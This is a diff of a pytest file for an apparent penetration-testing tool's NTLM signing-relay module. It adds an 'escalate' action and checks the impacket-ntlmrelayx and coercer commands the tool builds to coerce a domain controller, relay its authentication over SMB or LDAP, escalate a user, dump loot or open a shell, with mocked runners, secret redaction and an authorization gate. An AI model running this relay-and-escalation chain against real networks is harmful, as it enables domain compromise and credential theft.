@@ -152,6 +152,13 @@ def test_run_dispatch_binds(tmp_path):
 ACTIONS = ("dump", "escalate", "shell", "crawl")
 
 
+def _action_overrides(action, **extra):
+    params = {"action": action, **extra}
+    if action == "escalate":
+        params.update(delegate_from="relay_user", callback_name="relaybox", http_port="445")
+    return params
+
+
 def test_explicit_detect_preserves_receipt_and_preview(tmp_path):
     executor = get_executor("SIGNING-RELAY")
     runner = _Runner(smb={"braavos": SMB_OFF}, ldap={"braavos": LDAP_NONE})
@@ -174,6 +181,8 @@ def test_external_action_preview_and_dispatch(tmp_path, action, shell_cmd):
     runner = _Runner(smb={"braavos": SMB_OFF}, ldap={"braavos": LDAP_NONE})
     ctx = _ctx(_cfg(password="PreviewSecret!"), runner, tmp_path)
     overrides = {"action": action, "external_listener": "10.0.0.250:1445", "shell_cmd": shell_cmd}
+    if action == "escalate":
+        overrides.update(delegate_from="relay_user", callback_name="relaybox", http_port="445")
     plan = executor.plan(ctx, _finding(), overrides)
     assert runner.calls == []
     assert "PreviewSecret!" not in " ".join(plan.steps_preview)
@@ -181,8 +190,12 @@ def test_external_action_preview_and_dispatch(tmp_path, action, shell_cmd):
     argv = shlex.split(listener.split(": ", 1)[1])
     protocol = "ldap" if action == "escalate" else "smb"
     assert argv[:3] == ["impacket-ntlmrelayx", "-t", f"{protocol}://braavos"]
-    assert "-smb2support" in argv and "--no-http-server" in argv
-    assert argv[argv.index("--smb-port") + 1] == "1445"
+    if action == "escalate":
+        assert "--no-smb-server" in argv and "--http-port" in argv
+        assert argv[argv.index("--escalate-user") + 1] == "relay_user"
+    else:
+        assert "-smb2support" in argv and "--no-http-server" in argv
+        assert argv[argv.index("--smb-port") + 1] == "1445"
     if action == "dump":
         assert argv[argv.index("-l") + 1] == str(tmp_path / "loot")
     elif action == "escalate":
@@ -197,7 +210,8 @@ def test_external_action_preview_and_dispatch(tmp_path, action, shell_cmd):
     if action != "dump":
         assert "-l" not in argv
     coercion = next(s for s in plan.steps_preview if "coercer coerce" in s)
-    assert "-l 10.0.0.250:1445 -t braavos" in coercion
+    assert ("-l relaybox -t braavos" if action == "escalate"
+            else "-l 10.0.0.250:1445 -t braavos") in coercion
 
     receipt = executor.run(ctx, _finding(), overrides)
     tf = receipt["terminal_fact"]
@@ -211,7 +225,8 @@ def test_external_action_preview_and_dispatch(tmp_path, action, shell_cmd):
     assert all(s["ok"] for s in receipt["steps"])
     assert [c[:2] for c in runner.calls] == [["nxc", "smb"], ["nxc", "ldap"], ["coercer", "coerce"]]
     trigger = runner.calls[-1]
-    assert trigger[trigger.index("-l") + 1] == "10.0.0.250:1445"
+    assert trigger[trigger.index("-l") + 1] == (
+        "relaybox" if action == "escalate" else "10.0.0.250:1445")
     assert trigger[trigger.index("-t") + 1] == "braavos"
     assert receipt["mutation"]["applied"] is False
 
@@ -263,6 +278,7 @@ def test_action_selected_host_and_coerce_victim(tmp_path, action):
     executor = get_executor("SIGNING-RELAY")
     overrides = {"action": action, "hosts": "selected", "coerce_victim": "dc02",
                  "external_listener": "10.0.0.250"}
+    overrides = _action_overrides(action, **{k: v for k, v in overrides.items() if k != "action"})
     plan = executor.plan(ctx, _finding(), overrides)
     assert "-t dc02" in " ".join(plan.steps_preview)
     receipt = executor.run(ctx, _finding(), overrides)
@@ -293,7 +309,7 @@ def test_action_secret_guard_and_failed_trigger(tmp_path, action, fired):
         runner = _Runner(smb={"braavos": SMB_OFF}, ldap={"braavos": LDAP_NONE}, trigger=trigger)
         receipt = get_executor("SIGNING-RELAY").run(
             _ctx(_cfg(password="OperatorSecret!"), runner, tmp_path), _finding(),
-            overrides={"action": action, "external_listener": "10.0.0.250"})
+            overrides=_action_overrides(action, external_listener="10.0.0.250"))
         classification = "coercion_dispatched_external" if fired else "coerce_not_fired"
         assert receipt["terminal_fact"]["classification"] == classification
         assert receipt["terminal_fact"]["ok"] is False and receipt["complete"] is False
@@ -312,7 +328,7 @@ def test_action_preserves_relay_authorization_gate(tmp_path, action):
     ctx = _ctx(_cfg(), runner, tmp_path)
     ctx.authorizer = AuthorizedLabProvider(False)
     receipt = get_executor("SIGNING-RELAY").run(
-        ctx, _finding(), overrides={"action": action, "external_listener": "10.0.0.250"})
+        ctx, _finding(), overrides=_action_overrides(action, external_listener="10.0.0.250"))
     assert receipt["gate"] == {"classifier": "denied", "op": "relay"}
     assert receipt["complete"] is False and receipt["terminal_fact"] is None
     assert "gate_denied:relay" in receipt["errors"]
